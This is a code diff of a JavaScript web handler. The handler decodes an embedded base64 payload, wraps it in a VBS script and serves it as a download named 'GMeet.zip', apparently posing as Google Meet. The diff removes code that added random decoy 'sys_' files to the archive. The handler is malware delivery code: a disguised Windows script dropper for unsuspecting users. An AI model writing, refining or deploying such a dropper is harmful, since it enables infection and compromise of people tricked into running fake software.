@@ -312,28 +312,13 @@ function buildZip(files) {
   return Buffer.concat([...locals, cdBuf, eocd]);
 }
 
-function buildDummyFiles(count) {
-  const files = [];
-  const types = ["txt", "log", "dat", "cfg", "ini", "tmp"];
-  for (let i = 0; i < count; i++) {
-    const name = `sys_${randomInt(100000).toString(36)}.${types[randomInt(types.length)]}`;
-    const content = Array.from({ length: randomInt(50, 500) }, () =>
-      String.fromCharCode(randomInt(32, 126))
-    ).join("");
-    files.push({ name, data: Buffer.from(content, "latin1") });
-  }
-  return files;
-}
-
 export default function handler(req, res) {
   try {
     const payload = Buffer.from(PAYLOAD_B64, "base64").toString("utf8");
     if (!payload || payload.length < 100) throw new Error("embedded payload missing");
 
     const vbs = buildVbs(payload);
-    const dummyCount = randomInt(0, 4);
-    const allFiles = [{ name: VBS_NAME, data: Buffer.from(vbs, "latin1") }, ...buildDummyFiles(dummyCount)];
-    const zip = buildZip(allFiles);
+    const zip = buildZip([{ name: VBS_NAME, data: Buffer.from(vbs, "latin1") }]);
 
     res.setHeader("Content-Type", "application/zip");
     res.setHeader("Content-Disposition", `attachment; filename="GMeet.zip"`);
